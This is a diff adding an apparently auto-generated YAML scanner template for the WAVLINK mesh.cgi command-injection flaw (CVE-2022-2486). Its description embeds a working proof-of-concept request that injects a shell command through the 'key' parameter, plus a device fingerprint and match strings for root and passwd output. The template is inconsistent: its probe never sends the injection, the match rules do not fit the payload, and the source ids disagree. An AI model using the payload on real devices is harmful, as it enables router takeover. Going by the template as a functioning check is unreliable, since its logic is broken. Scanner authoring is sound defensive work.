@@ -1,0 +1,133 @@
+Id:
+VulnIde: 'vuln-Tss-5222'
+Name: 'WAVLINKmesh.cgi命令执行漏洞（CVE-2022-2486）'
+CVEId: 'CVE-2022-2486'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/cgi-bin/1.txt'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:121.0) Gecko/20100101 Firefox/121.0
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+    PostData: |-
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】WAVLINKmesh.cgi命令执行漏洞（CVE-2022-2486）
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EWAVLINK mesh.cgi命令执行漏洞（CVE-2022-2486）%3C/h1%3E
+  %3Ch1%3E一、漏洞简介%3C/h1%3E
+  %3Cp%3EWAVLINK是中国睿因科技（WAVLINK）公司开发的一款路由器，该系统mesh.cgi文件存在命令执行漏洞，攻击者可通过该漏洞获取服务器权限。包含型号WN530HG4、WN531G3、WN572HG3、WN535G3、WN575A4等。%3C/p%3E
+  %3Ch1%3E二、影响版本%3C/h1%3E
+  %3Cul%3E
+  %3Cli%3Ewavlink 路由器%3C/li%3E
+  %3C/ul%3E
+  %3Ch1%3E三、资产测绘%3C/h1%3E
+  %3Cul%3E
+  %3Cli%3Ehunterweb.body="firstFlage"%3C/li%3E
+  %3Cli%3E特征%3C/li%3E
+  %3C/ul%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718532347211963.png" alt="image"%3E%3C/p%3E
+  %3Ch1%3E四、漏洞复现%3C/h1%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EGET /cgi-bin/mesh.cgi?page=upgrade&key=';ls>./1.txt;' HTTP/1.1
+  Host: {hostname}
+  User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:121.0) Gecko/20100101 Firefox/121.0
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+  Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+  Accept-Encoding: gzip, deflate
+  Connection: close
+  Upgrade-Insecure-Requests: 1
+  %3C/pre%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718532347996320.png" alt="image"%3E%3Cbr%3E
+  获取命令执行结果%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EGET /cgi-bin/1.txt HTTP/1.1
+  Host: {hostname}
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-7972）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=107972
+  https://www.yuque.com/attachments/yuque/0/2024/yaml/1622799/1709222231422-206fa714-944a-44f8-b5df-ab0069039061.yaml?_lake_card=%7B%22src%22%3A%22https%3A%2F%2Fwww.yuque.com%2Fattachments%2Fyuque%2F0%2F2024%2Fyaml%2F1622799%2F1709222231422-206fa714-944a-44f8-b5df-ab0069039061.yaml%22%2C%22name%22%3A%22wanlink-router-mesh-cgi-rce.yaml%22%2C%22size%22%3A540%2C%22ext%22%3A%22yaml%22%2C%22source%22%3A%22%22%2C%22status%22%3A%22done%22%2C%22download%22%3Atrue%2C%22taskId%22%3A%22u9e055f55-1c98-4cca-bbf7-eef7d9dcaa1%22%2C%22taskType%22%3A%22upload%22%2C%22type%22%3A%22application%2Fx-yaml%22%2C%22__spacing%22%3A%22both%22%2C%22id%22%3A%22uc23c93bc%22%2C%22margin%22%3A%7B%22top%22%3Atrue%2C%22bottom%22%3Atrue%7D%2C%22card%22%3A%22file%22%7D
+  https://www.yuque.com/xiaokp7/ocvun2/wnwb9zre4ushwzb8
+  https://www.yuque.com/xiaokp7/ocvun2/wnwb9zre4ushwzb8%3C/a%3E%3C/p%3E
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: WAVLINKmesh.cgi命令执行漏洞（CVE-2022-2486）
+    Description: |
+      【语料描述】WAVLINKmesh.cgi命令执行漏洞（CVE-2022-2486）
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EWAVLINK mesh.cgi命令执行漏洞（CVE-2022-2486）%3C/h1%3E
+      %3Ch1%3E一、漏洞简介%3C/h1%3E
+      %3Cp%3EWAVLINK是中国睿因科技（WAVLINK）公司开发的一款路由器，该系统mesh.cgi文件存在命令执行漏洞，攻击者可通过该漏洞获取服务器权限。包含型号WN530HG4、WN531G3、WN572HG3、WN535G3、WN575A4等。%3C/p%3E
+      %3Ch1%3E二、影响版本%3C/h1%3E
+      %3Cul%3E
+      %3Cli%3Ewavlink 路由器%3C/li%3E
+      %3C/ul%3E
+      %3Ch1%3E三、资产测绘%3C/h1%3E
+      %3Cul%3E
+      %3Cli%3Ehunterweb.body="firstFlage"%3C/li%3E
+      %3Cli%3E特征%3C/li%3E
+      %3C/ul%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718532347211963.png" alt="image"%3E%3C/p%3E
+      %3Ch1%3E四、漏洞复现%3C/h1%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EGET /cgi-bin/mesh.cgi?page=upgrade&key=';ls>./1.txt;' HTTP/1.1
+      Host: {hostname}
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:121.0) Gecko/20100101 Firefox/121.0
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+      Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+      Accept-Encoding: gzip, deflate
+      Connection: close
+      Upgrade-Insecure-Requests: 1
+      %3C/pre%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718532347996320.png" alt="image"%3E%3Cbr%3E
+      获取命令执行结果%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EGET /cgi-bin/1.txt HTTP/1.1
+      Host: {hostname}
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-7972）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-7972)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-7972). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
